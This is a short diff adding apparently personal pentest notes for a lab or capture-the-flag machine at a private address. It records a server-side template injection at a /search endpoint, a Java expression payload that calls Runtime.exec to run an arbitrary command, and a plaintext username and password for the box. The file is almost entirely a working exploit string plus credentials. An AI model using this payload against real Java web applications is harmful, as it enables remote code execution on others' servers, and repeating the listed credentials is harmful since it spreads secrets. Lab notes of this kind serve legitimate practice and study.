@@ -1,0 +1,7 @@
+http://10.10.11.170:8080/search
+--> SSTI
+RCE-Payload:
+*{"".getClass().forName("java.lang.Runtime").getRuntime().exec("COMMAND")}
+
+user: woodenk
+pass: RedPandazRule
